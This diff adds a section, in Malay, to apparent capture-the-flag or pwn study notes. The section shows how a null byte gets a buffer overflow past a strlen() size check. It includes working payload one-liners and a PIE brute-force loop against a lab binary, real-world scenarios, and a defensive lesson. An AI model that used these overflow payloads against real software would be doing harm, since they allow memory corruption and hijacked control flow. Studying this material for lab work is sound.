@@ -326,6 +326,66 @@ Average ~8 cubaan je dapat (1/16 chance tiap run × 16 nilai per round).
 
 ---
 
+## 11. Null Byte Trick — Bypass strlen() Check
+
+Programmer guna `strlen()` untuk check saiz input sebelum copy ke buffer. Tapi `strlen()` berhenti kat `\x00`, manakala `read()` / `memcpy()` guna byte count sebenar.
+
+```c
+int received = read(0, tmp_input, size);     // baca semua bytes
+size_t string_length = strlen(tmp_input);    // kira sampai \x00 je
+assert(string_length < 37);                  // check ni boleh ditipu
+memcpy(&data.input, tmp_input, received);    // copy SEMUA bytes dari read()
+```
+
+### Cara exploit
+
+Letak `\x00` awal dalam payload → `strlen` nampak pendek → assertion pass → `memcpy` salin semua bytes termasuk overflow payload:
+
+```text
+bytes 0-35:   A A A A ... (36 bytes padding)
+byte  36:     \x00        ← strlen berhenti sini, nampak 36 sahaja
+bytes 37-87:  A A A A ... (51 bytes padding)
+bytes 88-89:  \x45\x1c    ← overwrite return address (2 bytes)
+```
+
+```bash
+python3 -c "import sys; sys.stdout.buffer.write(b'A'*36 + b'\x00' + b'A'*51 + bytes.fromhex('451c'))" \
+  | /challenge/target
+```
+
+Kalau PIE, brute force nibble ke-4:
+
+```bash
+for x in 0 1 2 3 4 5 6 7 8 9 a b c d e f; do
+    python3 -c "import sys; sys.stdout.buffer.write(b'A'*36 + b'\x00' + b'A'*51 + bytes.fromhex('45${x}c'))" \
+    | /challenge/target 2>/dev/null | grep -q "flag\|win" && echo "GOT: ${x}c45" && break
+done
+```
+
+### Kenapa ini berlaku dalam real world
+
+**Perbezaan asas:**
+
+| Function | Berhenti bila | Guna untuk |
+| :--- | :--- | :--- |
+| `strlen()` | jumpa `\x00` | text / string |
+| `read()` | dapat N bytes | binary data |
+| `memcpy()` | lepas N bytes | binary data |
+
+Bila developer mix dua dunia ni (guna `strlen` untuk check binary data), ada gap.
+
+**Contoh senario nyata:**
+
+1. **File upload handler** — user upload gambar (binary). Programmer check saiz guna `strlen(filename)` tapi copy guna `fread()` count. Letak `\x00` dalam filename → bypass check, overflow buffer nama fail.
+
+2. **Network packet parser** — protocol hantar `[length_byte][data]`. Programmer ignore `length_byte` dan guna `strlen(data)` untuk validate. Attacker hantar packet dengan `\x00` awal → `strlen` nampak kosong, tapi data sebenar masih ada di belakang.
+
+3. **Login form** — `username` field. Programmer check `strlen(username) < 32` untuk elak overflow. Attacker hantar `admin\x00AAAA...` → `strlen` nampak 5 ("admin"), tapi `memcpy` salin semua 36+ bytes ke stack buffer.
+
+**Moral:** Jangan guna `strlen()` untuk check saiz data yang mungkin ada `\x00` dalam tengah-tengah. Guna `read()` return value atau explicit size terus.
+
+---
+
 ## 11. Stack Canary Bypass
 
 Canary = nilai random 8 bytes antara local vars dan saved rbp. LSB sentiasa `0x00`. Program check canary sebelum `ret` — kalau berubah, terus crash.
